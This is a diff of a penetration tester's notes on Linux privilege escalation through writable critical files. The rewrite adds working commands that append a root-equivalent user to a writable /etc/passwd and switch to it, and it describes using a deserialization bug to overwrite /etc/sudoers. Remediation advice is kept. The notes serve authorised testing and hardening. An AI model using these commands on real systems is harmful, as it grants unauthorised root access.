@@ -1,33 +1,35 @@
-# Privilege Escalation — Writable Sensitive Files
+# Writable Sensitive Files
 
-Observed on ~2 hosts. A security-critical system file was writable (directly, or indirectly
-via another flaw), allowing the attacker to grant themselves root.
+A security-critical file I can write (directly, or via another flaw) = self-granted root.
+Check the crown jewels early. ~2 boxes.
 
-## Patterns exploited
+```bash
+ls -la /etc/passwd /etc/shadow /etc/sudoers /etc/sudoers.d/
+find /etc -writable -type f 2>/dev/null
+```
 
-- **World-writable `/etc/passwd`.** Appended a new entry with UID `0` and a known password
-  hash, creating a second root-equivalent account, then switched to it.
-- **Writable `sudoers` via another flaw.** A root-run service with a deserialization bug
-  (see [deserialization](../initial-access/deserialization.md)) was used to overwrite
-  `/etc/sudoers`, granting the attacker unrestricted sudo.
+## World-writable `/etc/passwd`
 
-## Lesson learned
+Add a second UID-0 user with a password hash I control, then switch to it:
 
-Check write access to the crown-jewel files early: `/etc/passwd`, `/etc/shadow`,
-`/etc/sudoers`, `/etc/sudoers.d/*`, and anything root reads at boot. A single writable one
-ends the engagement.
+```bash
+openssl passwd -1 -salt boaz password123          # make a hash
+echo 'boaz:<hash>:0:0:boaz:/root:/bin/bash' >> /etc/passwd
+su boaz          # uid=0(root)
+```
 
-## Root cause
+## Writable `sudoers` via another flaw
 
-Incorrect permissions on critical system files, or a privileged process that can be coerced
-into writing them — breaking the integrity guarantees the OS relies on.
+On one box a root-run service with a deserialization bug
+([deserialization](../initial-access/deserialization.md)) was coerced into overwriting
+`/etc/sudoers`, granting me unrestricted sudo.
 
-## Defensive remediation
+## Root cause & fix
 
-- **Enforce correct permissions:** `/etc/passwd` `0644 root:root`, `/etc/shadow`
-  `0640 root:shadow`, `/etc/sudoers` `0440 root:root`; audit with configuration management.
-- **File-integrity monitoring** on these files with alerting on any change.
-- Run privileged services under least privilege and patch the flaws (deserialization,
-  path traversal) that let them write where they shouldn't.
-- Consider immutable attributes (`chattr +i`) and mandatory access control (SELinux /
-  AppArmor) to constrain what even root services may write.
+Wrong permissions on a critical file, or a privileged process that can be made to write it.
+
+**Fix (blue team):** `/etc/passwd 0644`, `/etc/shadow 0640 root:shadow`,
+`/etc/sudoers 0440 root:root`; FIM with alerting; patch the flaws that let services write
+where they shouldn't; consider `chattr +i` and MAC (SELinux/AppArmor).
+
+*— boaz*
